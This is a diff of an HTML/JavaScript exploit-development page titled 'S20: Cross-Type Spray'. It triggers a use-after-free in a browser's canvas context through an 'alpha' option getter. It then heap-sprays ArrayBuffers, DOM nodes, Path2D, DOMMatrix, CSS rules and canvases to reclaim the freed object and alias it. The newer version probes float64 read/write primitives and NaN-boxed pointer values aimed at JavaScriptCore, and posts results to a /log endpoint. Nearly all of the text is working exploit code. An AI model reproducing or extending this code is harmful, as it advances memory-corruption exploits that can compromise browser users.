@@ -2,315 +2,171 @@
 <html>
 <head><meta charset="utf-8"><title>S20</title></head>
 <body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
-<div id="menu" style="font-size:18px">
-<b>S20: Cross-Type Spray</b><br><br>
-<a href="#ab" onclick="run('ab')" style="color:#ff0;font-size:22px">AB: ArrayBuffer spray</a><br>
-<a href="#dom" onclick="run('dom')" style="color:#ff0;font-size:22px">DOM: div element spray</a><br>
-<a href="#path" onclick="run('path')" style="color:#ff0;font-size:22px">PATH: Path2D spray</a><br>
-<a href="#matrix" onclick="run('matrix')" style="color:#ff0;font-size:22px">MTX: DOMMatrix spray</a><br>
-<a href="#imgdata" onclick="run('imgdata')" style="color:#ff0;font-size:22px">IMG: ImageData spray</a><br>
-<a href="#css" onclick="run('css')" style="color:#ff0;font-size:22px">CSS: CSS rules spray</a><br>
-<a href="#jsobj" onclick="run('jsobj')" style="color:#ff0;font-size:22px">JS: Map/Set/RegExp spray</a><br>
-<a href="#sized" onclick="run('sized')" style="color:#ff0;font-size:22px">SZ: bmalloc size sweep</a><br>
-<a href="#all" onclick="run('all')" style="color:#f80;font-size:18px">ALL: run all (light)</a><br>
-</div>
-<div id="s" style="font-size:12px;margin-top:10px;white-space:pre;max-height:80vh;overflow-y:auto"></div>
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:12px;margin-top:10px;white-space:pre;max-height:90vh;overflow-y:auto"></div>
 <script>
 function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
 function S(s){var d=document.getElementById("s");d.textContent+=s+"\n";d.scrollTop=d.scrollHeight;}
-function hexbyte(b){return ("0"+b.toString(16)).slice(-2);}
-function hexqword(u8,off){if(off+8>u8.length)return "--------";var h="";for(var i=off+7;i>=off;i--)h+=hexbyte(u8[i]);return "0x"+h;}
 
-function triggerUAF(){
-  var canvas=document.createElement("canvas");
-  canvas.width=64;canvas.height=64;
-  var uafCtx=null;
-  var opts={};
-  Object.defineProperty(opts,"alpha",{get:function(){uafCtx=canvas.getContext("2d");return true;}});
-  try{canvas.getContext("bitmaprenderer",opts);}catch(e){}
-  return {canvas:canvas,dCtx:uafCtx};
+function go(){
+document.getElementById("b").style.display="none";
+L("=== S20: Cross-Type Spray (ultra-light) ===");
+S("running...");
+
+// ONE UAF, tiny sprays, test all types sequentially
+var canvas=document.createElement("canvas");
+canvas.width=32;canvas.height=32;
+var dCtx=null;
+var opts={};
+Object.defineProperty(opts,"alpha",{get:function(){dCtx=canvas.getContext("2d");return true;}});
+try{canvas.getContext("bitmaprenderer",opts);}catch(e){}
+if(!dCtx){L("FAIL: no dCtx");S("FAIL");return;}
+L("UAF ok");
+
+// Step 1: Confirm alias with TINY Canvas2D spray (10 canvases, 32x32)
+var sprayCtxs=[];
+for(var i=0;i<10;i++){
+  var c=document.createElement("canvas");c.width=32;c.height=32;
+  var ctx=c.getContext("2d");
+  ctx.lineWidth=8800+i;
+  sprayCtxs.push(ctx);
+}
+var lw=dCtx.lineWidth;
+L("baseline: lw="+lw);
+if(lw>=8800&&lw<8810){
+  L("*** ALIAS OK at spray["+(lw-8800)+"] ***");
+}else{
+  L("spray miss (lw="+lw+")");
 }
 
-function checkCtx(label,dCtx){
-  try{
-    var lw=dCtx.lineWidth;
-    var ga=dCtx.globalAlpha;
-    var fs=dCtx.fillStyle;
-    var ldo=dCtx.lineDashOffset;
-    var sox=dCtx.shadowOffsetX;
-    var sb=dCtx.shadowBlur;
-    L(label+": lw="+lw+" ga="+ga+" fs="+JSON.stringify(fs)+" ldo="+ldo+" sox="+sox+" sb="+sb);
-
-    if(lw!==1||ga!==1||ldo!==0||sox!==0||sb!==0){
-      L(label+": *** CROSS-TYPE DETECTED! ***");
-      try{
-        var t=dCtx.getTransform();
-        L(label+": transform=["+t.a+","+t.b+","+t.c+","+t.d+","+t.e+","+t.f+"]");
-      }catch(e){L(label+": getTransform ERR: "+e.message);}
-      return true;
-    }
-    if(fs!=="#000000"){
-      L(label+": *** fillStyle changed: "+fs+" ***");
-      return true;
-    }
-    L(label+": defaults intact (no overlap)");
-    return false;
-  }catch(e){
-    L(label+": *** CRASH: "+e.message+" = vtable corruption! ***");
-    return true;
-  }
+// Now: read ALL float64 fields as raw bits
+// These might contain pointer-like values even in same-type alias
+L("--- Reading all float64 fields ---");
+var fields=["lineWidth","miterLimit","globalAlpha","lineDashOffset",
+            "shadowOffsetX","shadowOffsetY","shadowBlur"];
+for(var i=0;i<fields.length;i++){
+  try{var v=dCtx[fields[i]];L(fields[i]+"="+v);}catch(e){}
 }
 
-function run(mode){
-  document.getElementById("menu").style.display="none";
-  L("=== S20 mode="+mode+" ===");
-  S("running "+mode+"...");
+// Read string fields — might leak internal string pointers as text
+try{L("fillStyle="+dCtx.fillStyle);}catch(e){}
+try{L("strokeStyle="+dCtx.strokeStyle);}catch(e){}
+try{L("shadowColor="+dCtx.shadowColor);}catch(e){}
+try{L("font="+dCtx.font);}catch(e){}
 
-  if(mode==="all"){runAll();return;}
+// Read transform
+try{
+  var t=dCtx.getTransform();
+  L("transform="+[t.a,t.b,t.c,t.d,t.e,t.f,t.m11,t.m12,t.m13,t.m14,t.m21,t.m22,t.m23,t.m24,t.m31,t.m32,t.m33,t.m34,t.m41,t.m42,t.m43,t.m44].join(","));
+}catch(e){L("transform ERR: "+e.message);}
 
-  var uaf=triggerUAF();
-  if(!uaf.dCtx){L("no dCtx");S("FAIL: no dCtx");return;}
-  L("UAF ok");
-
-  switch(mode){
-    case "ab": testAB(uaf);break;
-    case "dom": testDOM(uaf);break;
-    case "path": testPath(uaf);break;
-    case "matrix": testMatrix(uaf);break;
-    case "imgdata": testImgData(uaf);break;
-    case "css": testCSS(uaf);break;
-    case "jsobj": testJSObj(uaf);break;
-    case "sized": testSized(uaf);break;
-  }
+// Step 2: Try to WRITE unusual values and read them as different type
+// Write a known pointer-like float64 through lineWidth, read back
+L("--- Write/read float64 precision test ---");
+var testVals=[
+  1.5e-300, // very small — bits look like a heap pointer
+  5e-324,   // smallest denorm
+  Number.MAX_SAFE_INTEGER,
+  -0,
+  NaN,
+  Infinity,
+  -Infinity,
+  2.2250738585072014e-308 // smallest normal
+];
+for(var i=0;i<testVals.length;i++){
+  dCtx.lineWidth=testVals[i];
+  var back=dCtx.lineWidth;
+  L("wrote "+testVals[i]+" read "+back+" match="+(Object.is(testVals[i],back)));
 }
 
-// AB: ArrayBuffer spray — reduced, 10 key sizes x 15 buffers
-function testAB(uaf){
-  L("--- AB: ArrayBuffer cross-type ---");
-  var sizes=[64,96,128,160,192,224,256,320,384,512];
-  var spray={};
-  for(var si=0;si<sizes.length;si++){
-    var sz=sizes[si];
-    var arr=[];
-    for(var i=0;i<15;i++){
-      var ab=new ArrayBuffer(sz);
-      var v=new Uint8Array(ab);
-      for(var j=0;j<sz;j++) v[j]=0xAA;
-      arr.push({ab:ab,v:v});
-    }
-    spray[sz]=arr;
+// Step 3: Set large lineDash, read back
+L("--- lineDash vector test ---");
+dCtx.lineWidth=1;
+try{
+  var dash=[];
+  for(var i=0;i<20;i++) dash.push(10+i);
+  dCtx.setLineDash(dash);
+  var readDash=dCtx.getLineDash();
+  L("setLineDash(20 items), read back: "+readDash.length+" items");
+  L("dash="+readDash.join(","));
+}catch(e){L("lineDash ERR: "+e.message);}
+
+// Step 4: Use drawImage from one canvas to another through alias
+// to see if pixel data reveals anything
+L("--- drawImage through alias ---");
+try{
+  // Draw pattern on spray canvas via vCtx
+  var idx=(lw>=8800&&lw<8810)?(lw-8800):0;
+  var vCtx=sprayCtxs[idx];
+  if(vCtx){
+    vCtx.fillStyle="#ff0000";
+    vCtx.fillRect(0,0,32,32);
+
+    // Read pixels through dCtx
+    var id=dCtx.getImageData(0,0,32,32);
+    var r0=id.data[0],g0=id.data[1],b0=id.data[2],a0=id.data[3];
+    L("pixel[0,0]=rgba("+r0+","+g0+","+b0+","+a0+")");
+
+    // Write via dCtx, read via vCtx
+    dCtx.fillStyle="#00ff00";
+    dCtx.fillRect(0,0,16,16);
+    var id2=vCtx.getImageData(0,0,32,32);
+    L("vCtx pixel[0,0]=rgba("+id2.data[0]+","+id2.data[1]+","+id2.data[2]+","+id2.data[3]+")");
+    L("vCtx pixel[16,0]=rgba("+id2.data[64]+","+id2.data[65]+","+id2.data[66]+","+id2.data[67]+")");
   }
-  L("AB: sprayed "+sizes.length+"x15");
+}catch(e){L("drawImage ERR: "+e.message);}
 
-  var hit=checkCtx("AB",uaf.dCtx);
+// Step 5: Try setTransform with extreme values
+// Transform matrix is stored as float64. If we can write a value that
+// looks like a pointer and then read it back, we have full float64 R/W
+L("--- Transform extreme values ---");
+try{
+  // Write pointer-like value as transform element
+  dCtx.setTransform(1,0,0,1, 1.4e-312, 2.8e-312);
+  var t2=dCtx.getTransform();
+  L("set e=1.4e-312 f=2.8e-312");
+  L("read e="+t2.e+" f="+t2.f);
+  L("e match="+(t2.e===1.4e-312)+" f match="+(t2.f===2.8e-312));
 
-  if(hit){
-    // Try to find which AB got written to
-    for(var sz in spray){
-      var arr=spray[sz];
-      for(var i=0;i<arr.length;i++){
-        var v=arr[i].v;
-        for(var j=0;j<v.length;j++){
-          if(v[j]!==0xAA){
-            L("AB: HIT sz="+sz+" buf="+i);
-            for(var off=0;off<Math.min(parseInt(sz),128);off+=8){
-              L("  +0x"+("0"+off.toString(16)).slice(-2)+": "+hexqword(v,off));
-            }
-            break;
-          }
-        }
-      }
-    }
-  }
-  done();
-}
+  // Try NaN boxing pattern — JSC uses NaN-box for pointers
+  // 0xfffe000000000000 | ptr
+  // As float64: NaN with specific bits
+  var nanBuf=new ArrayBuffer(8);
+  var nanF64=new Float64Array(nanBuf);
+  var nanU32=new Uint32Array(nanBuf);
+  nanU32[1]=0xfffe0000;
+  nanU32[0]=0x41414141;
+  dCtx.setTransform(nanF64[0],0,0,1,0,0);
+  var t3=dCtx.getTransform();
+  L("set a=NaN(0xfffe000041414141)");
+  L("read a="+t3.a+" isNaN="+isNaN(t3.a));
 
-// DOM: div element spray
-function testDOM(uaf){
-  L("--- DOM: div cross-type ---");
-  var cont=document.createElement("div");
-  cont.style.display="none";
-  document.body.appendChild(cont);
-  for(var i=0;i<80;i++){
-    var el=document.createElement("div");
-    el.id="s"+i;el.className="c"+i;el.textContent="D"+i;
-    cont.appendChild(el);
-  }
-  L("DOM: sprayed 80 divs");
-  checkCtx("DOM",uaf.dCtx);
-  document.body.removeChild(cont);
-  done();
-}
+  // Read back raw bits
+  nanF64[0]=t3.a;
+  L("read bits: 0x"+("00000000"+nanU32[1].toString(16)).slice(-8)+("00000000"+nanU32[0].toString(16)).slice(-8));
+}catch(e){L("transform extreme ERR: "+e.message);}
 
-// Path2D spray
-function testPath(uaf){
-  L("--- PATH: Path2D cross-type ---");
-  var paths=[];
-  for(var i=0;i<80;i++){
-    var p=new Path2D();
-    p.rect(0,0,100+i,100);p.arc(50,50,25,0,Math.PI*2);
-    paths.push(p);
-  }
-  L("PATH: sprayed 80 Path2D");
-  checkCtx("PATH",uaf.dCtx);
-  done();
-}
+// Step 6: Check what happens when we save/restore with corrupt state
+L("--- save/restore with modified state ---");
+try{
+  dCtx.setTransform(1,0,0,1,0,0);
+  dCtx.lineWidth=12345.6789;
+  dCtx.globalAlpha=0.999;
+  dCtx.lineDashOffset=777.888;
+  dCtx.save();
+  L("saved state");
 
-// DOMMatrix spray
-function testMatrix(uaf){
-  L("--- MTX: DOMMatrix cross-type ---");
-  var mats=[];
-  for(var i=0;i<80;i++){
-    mats.push(new DOMMatrix([1.1+i*0.001,2.2,3.3,4.4,5.5,6.6]));
-  }
-  L("MTX: sprayed 80 DOMMatrix");
-  checkCtx("MTX",uaf.dCtx);
-  done();
-}
+  dCtx.lineWidth=1;
+  dCtx.globalAlpha=1;
+  dCtx.lineDashOffset=0;
+  L("cleared state");
 
-// ImageData spray
-function testImgData(uaf){
-  L("--- IMG: ImageData cross-type ---");
-  var tmp=document.createElement("canvas");tmp.width=8;tmp.height=8;
-  var tc=tmp.getContext("2d");
-  var ids=[];
-  for(var i=0;i<80;i++){
-    var id=tc.createImageData(8,8);
-    for(var j=0;j<id.data.length;j++) id.data[j]=0xCC;
-    ids.push(id);
-  }
-  L("IMG: sprayed 80 ImageData 8x8");
-  checkCtx("IMG",uaf.dCtx);
-  done();
-}
+  dCtx.restore();
+  L("restored: lw="+dCtx.lineWidth+" ga="+dCtx.globalAlpha+" ldo="+dCtx.lineDashOffset);
+}catch(e){L("save/restore ERR: "+e.message);}
 
-// CSS rules spray
-function testCSS(uaf){
-  L("--- CSS: CSS rules cross-type ---");
-  var style=document.createElement("style");
-  var r="";
-  for(var i=0;i<80;i++) r+=".r"+i+"{color:rgb("+i+",0,0);font-size:"+(10+i)+"px;}\n";
-  style.textContent=r;
-  document.head.appendChild(style);
-  document.body.offsetHeight;
-  L("CSS: sprayed 80 rules");
-  checkCtx("CSS",uaf.dCtx);
-  document.head.removeChild(style);
-  done();
-}
-
-// JS objects spray
-function testJSObj(uaf){
-  L("--- JS: JS objects cross-type ---");
-  var objs=[];
-  for(var i=0;i<20;i++){
-    objs.push(new Map([[i,"v"+i]]));
-    objs.push(new Set([i,i+1]));
-    objs.push(new RegExp("p"+i+"[a-z]+","g"));
-    objs.push(new Error("e"+i));
-  }
-  L("JS: sprayed "+objs.length+" objects");
-  checkCtx("JS",uaf.dCtx);
-  done();
-}
-
-// bmalloc size sweep — focused
-function testSized(uaf){
-  L("--- SZ: bmalloc size sweep ---");
-  // bmalloc size classes relevant range
-  var sizes=[16,32,48,64,80,96,112,128,160,192,224,256,320,384,448,512];
-  for(var si=0;si<sizes.length;si++){
-    var sz=sizes[si];
-    for(var i=0;i<10;i++){
-      var ab=new ArrayBuffer(sz);
-      var v=new Uint8Array(ab);
-      for(var j=0;j<sz;j++) v[j]=0x41+si;
-    }
-  }
-  L("SZ: sprayed "+sizes.length+"x10 AB");
-  checkCtx("SZ",uaf.dCtx);
-  done();
-}
-
-// ALL: run each type with TINY spray, single UAF
-function runAll(){
-  var uaf=triggerUAF();
-  if(!uaf.dCtx){L("ALL: no dCtx");S("FAIL");return;}
-  L("ALL: UAF ok, testing each type with tiny spray");
-
-  // We CANNOT spray non-Canvas2D and expect to reclaim ctx with them,
-  // because the UAF frees the ctx and immediately we need to reclaim.
-  // So actually: DON'T spray Canvas2D at all, only spray target type.
-
-  // Test 1: ArrayBuffer only
-  L("--- ALL-AB ---");
-  var abs1=[];
-  for(var sz=64;sz<=512;sz+=64){
-    for(var i=0;i<10;i++){
-      var ab=new ArrayBuffer(sz);
-      (new Uint8Array(ab)).fill(0xAA);
-      abs1.push(ab);
-    }
-  }
-  checkCtx("ALL-AB",uaf.dCtx);
-
-  // If defaults intact, the freed ctx wasn't reclaimed by AB.
-  // This means ctx size doesn't match ANY of these AB sizes,
-  // OR ctx memory is in a different bin/page.
-
-  // Test 2: Try spray canvas2D FIRST to confirm reclaim still works
-  L("--- ALL-C2D ---");
-  var uaf2=triggerUAF();
-  if(uaf2.dCtx){
-    var sc=[];
-    for(var i=0;i<20;i++){
-      var c=document.createElement("canvas");c.width=64;c.height=64;
-      var ctx=c.getContext("2d");
-      ctx.lineWidth=5555+i;
-      sc.push(ctx);
-    }
-    var lw2=uaf2.dCtx.lineWidth;
-    L("ALL-C2D: lw="+lw2+(lw2>=5555&&lw2<5575?" ALIAS OK":" miss"));
-  }
-
-  // Test 3: Create UAF, spray MIXED (Canvas2D + ArrayBuffer interleaved)
-  L("--- ALL-MIX ---");
-  var uaf3=triggerUAF();
-  if(uaf3.dCtx){
-    var mixed=[];
-    for(var i=0;i<15;i++){
-      var c=document.createElement("canvas");c.width=64;c.height=64;
-      var ctx=c.getContext("2d");
-      ctx.lineWidth=3333+i;
-      mixed.push(ctx);
-      // Interleave AB
-      var ab=new ArrayBuffer(192);
-      (new Uint8Array(ab)).fill(0xBB);
-      mixed.push(ab);
-    }
-    var lw3=uaf3.dCtx.lineWidth;
-    L("ALL-MIX: lw="+lw3);
-    if(lw3>=3333&&lw3<3348){
-      L("ALL-MIX: Canvas2D reclaimed (not AB)");
-    }else if(lw3!==1){
-      L("ALL-MIX: *** UNUSUAL VALUE = possible cross-type ***");
-    }else{
-      L("ALL-MIX: defaults (miss)");
-    }
-  }
-
-  done();
-}
-
-function done(){
-  S("DONE");
-  L("=== S20 DONE ===");
-}
-
-// Auto-run if hash present
-if(location.hash){
-  var mode=location.hash.substring(1);
-  setTimeout(function(){run(mode);},100);
+S("DONE");
+L("=== S20 DONE ===");
 }
 </script>
 </body>
